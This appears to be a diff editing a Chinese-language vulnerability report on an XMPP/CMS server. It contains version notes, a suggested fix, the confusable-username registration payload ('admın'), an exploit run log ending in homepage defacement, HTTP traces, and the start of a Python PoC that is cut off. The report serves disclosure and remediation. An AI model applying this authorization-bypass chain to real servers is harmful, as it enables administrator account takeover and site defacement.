-**版本边界与修复建议。** 官方源码历史仅用于版本线索，不替代上面的受测 JAR。2022-05-18 的 `be0eb669f87392affb67adddabd1571351e3ae40` 在属性重构时把双侧 `toLowerCase` 比较改为 `equalsIgnoreCase`；检查过的 v4.7.5 仍用旧比较，v4.8.0beta 是包含该提交的最早标签，检查过的 v4.8.0、v4.9.2、v5.0.0 与 v5.1.2 有新比较。这个结论只覆盖身份策略行为；完整攻击链只在 5.1.2 运行验证，中间补丁版本和各分支末端未逐一测试。没有确认的修复版本；抓取时的 upstream `main` 仍有此检查。
+**版本线索。** 2022-05-18 的提交 `be0eb669f87392affb67adddabd1571351e3ae40` 把两侧 `toLowerCase` 比较改为 `equalsIgnoreCase`。核对过的 v4.7.5 仍是旧比较；v4.8.0beta 是包含该提交的最早标签，检查过的 v4.8.0、v4.9.2、v5.0.0 和 v5.1.2 使用新比较。完整链条只在 5.1.2 上验证过，不能据此断言其他版本都能复现；也没有确认已修复版本。抓取源码时 upstream `main` 仍保留这一检查。
 
-建议在默认授权策略中，仅当认证账户与请求授权账户按**账户存储所用的同一规范化规则**确认为同一主体时才放行；不同主体必须经过明确且授权的代理策略。不要仅靠 Unicode 大小写折叠判断是否同一用户。回归测试应在真实 XMPP 注册及 SASL PLAIN 路径中注册 `admın`、确认它与 `admin` 是两个账户、再断言前者的密码不能授权 `admin` 或修改其密码；同时验证正常同账户登录、合法配置下的代理授权、关闭注册或密码修改时的拒绝。该修复为建议，未验证为已发布补丁。
+修复方向是让授权比较与账户存储使用**同一套规范化规则**：只有两者确定指向同一账户时才按默认策略放行，不同账户则需要明确的代理授权。不能只凭 Unicode 大小写折叠判断账户身份；这只是修复建议，并非已验证的补丁。
 
 ### 利用与验证
 
@@ -1603,9 +1603,9 @@ public final class LaborisPlugin implements Plugin {
 python3 poc/happycms_exploit.py 192.168.247.128
 ```
 
-脚本不接收已有管理员密码，也不使用 SSH；它生成注册口令与新管理员口令并在本机临时状态文件中短暂保存注册口令以支持失败重试。交付版本在成功结束时删除该状态文件。运行记录使用的是仅少了最后一行状态清理的上一版；交付文件 SHA-256 `9aae6794c1ab623622a0366bb1de4f560c8465d9fd2ae2c1a408e71d02363c0f` 已通过 `py_compile`，清理后未再次运行。
+脚本会自己生成注册密码和新的管理员密码；为支持失败重试，会暂时把注册密码保存到本地状态文件。记录中的运行版本与下方脚本只相差成功后删除状态文件这一行；加入清理后通过了 `py_compile`，但未重新进行端到端测试。
 
-**脚本推导的 XMPP 输入，非保留的原始抓包；密码已替换为标记，替换后不可直接重放：**
+**脚本构造的 XMPP 输入**（密码已替换为标记，不是保留的原始抓包）：
 
 ```xml
 <iq type="set" id="reg1"><query xmlns="jabber:iq:register"><username>admın</username><password>[REDACTED_RANDOM_PASSWORD]</password></query></iq>
@@ -1615,7 +1615,7 @@ python3 poc/happycms_exploit.py 192.168.247.128
 
 第二行显示的是待编码输入的说明，并非真正发送的 Base64 字节。脚本还绑定资源 `laboris`。
 
-**保留的运行记录，2026-11-28 05:22 UTC：** 初始未登录首页 HTTP 200 且无目标标记；脚本输出如下。这是一次被记录的完整成功运行，不提供未记录的尝试总数。
+**运行记录：** 未登录首页起初返回 HTTP 200，页面没有目标标记；随后脚本输出：
 
 ```txt
 Baseline: HTTP 200, marker absent
@@ -1626,15 +1626,15 @@ Baseline: HTTP 200, marker absent
 [5/5] Verified public homepage: http://192.168.247.128:9090/ -> Hacked by Laboris
 ```
 
-**真实的未登录访问控制请求与响应**，来自 `http-plugin-admin-noauth.raw`；仅将 `JSESSIONID` 值替换为 `[REDACTED_JSESSIONID]`，因此该 cookie 长度与原值不同、不能按此文本重放，其余显示字段保留：
+**未登录访问插件管理页的请求与响应：** `JSESSIONID` 已脱敏，以下 cookie 不可直接重放：
 
-```javascript
+```http
 GET /plugin-admin.jsp HTTP/1.1
 Host: 192.168.247.128:9090
 Connection: close
 ```
 
-```javascript
+```http
 HTTP/1.1 302 Found
 Date: Sat, 28 Nov 2026 05:37:22 GMT
 Content-Security-Policy: default-src 'self'; style-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline' 'unsafe-eval'; base-uri 'self'; form-action 'self'; img-src 'self' igniterealtime.org;
@@ -1648,15 +1648,15 @@ Connection: close
 
 **验证记录说明：** 插件安装的 `POST /plugin-admin.jsp` 及其响应未保留原始抓包。下面脚本中的 `http_install` 与 `multipart` 展示了请求字段和 JAR 的构造，不能将其当作实际捕获的流量。
 
-**真实的独立未登录公开首页请求与响应**，来自 `http-public-homepage.raw`：
+**独立访问公开首页的请求与响应：**
 
-```javascript
+```http
 GET / HTTP/1.1
 Host: 192.168.247.128:9090
 Connection: close
 ```
 
-```javascript
+```http
 HTTP/1.1 200 OK
 Date: Sat, 28 Nov 2026 05:31:50 GMT
 Content-Security-Policy: default-src 'self'; style-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline' 'unsafe-eval'; base-uri 'self'; form-action 'self'; img-src 'self' igniterealtime.org;
@@ -1668,9 +1668,9 @@ Connection: close
 <!doctype html><html><body>Hacked by Laboris</body></html>
 ```
 
-这个 200 正文证明页面被改变；它不等同于缺失的上传触发报文。预期的安全行为是 `admın` 的密码无法取得 `admin` 授权，后续密码修改和插件上传均不应发生。
+公开首页的 200 响应说明页面确实被改写，但它不能替代缺失的插件上传抓包。
 
-**完整 Python PoC，逐字对应 `poc/happycms_exploit.py`：**
+**完整 Python PoC：**
 
 ```py
 #!/usr/bin/env python3
